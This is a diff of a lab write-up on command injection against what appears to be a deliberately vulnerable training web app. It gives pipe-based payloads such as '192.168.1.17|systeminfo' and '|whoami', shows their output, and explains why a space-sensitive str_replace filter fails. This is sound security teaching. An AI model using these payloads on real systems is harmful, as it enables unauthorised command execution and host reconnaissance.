@@ -31,21 +31,17 @@ Other bypasses at Medium:
     Logical OR: 192.168.1.17 || ipconfig
 
    ### 2 Operator (High)
-
-    Blocked characters: &, ;, ||, | (pipe + space), -, $, (, ), `
-
-    Payload tested: 192.168.1.17|systeminfo (di input tertulis ping 192.168.1.17|systeminfo tanpa spasi setelah |)
-
-    Executed command: ping 192.168.1.17|systeminfo
+Payload tested: 192.168.1.17|systeminfo
+Executed command: ping 192.168.1.17|systeminfo
+Observation: systeminfo is executed and its output is returned in the response.
 ![ci high](assets/ci3.png)
-    Observation: systeminfo executes and discloses full host details (OXNOEL, Windows 11 Home Single Language, OS build, hardware, network adapters, etc.).
-
-Reason:
-The High filter uses str_replace() to remove | (pipe followed by a space) along with several other characters. Because there is no space directly after |, the string |systeminfo does not match '| ' and bypasses the filter. The shell still interprets | as a pipe and executes systeminfo.
+  Reason:
+The High filter strips | (pipe followed by a space) using str_replace(), along with &, ;, ||, -, $, (, ), and backticks. Because the payload uses | without a space before the next command, the substring | is not present and the filter does not remove it. The shell still interprets | as a pipe operator and executes systeminfo.
 
 Other bypasses at High:
 
-    Avoid | (pipe + space) and -, $, (, ), backticks:
     192.168.1.17|whoami
+
+    192.168.1.17|dir
+
     192.168.1.17|tasklist
-    192.168.1.17|type C:\Windows\win.ini
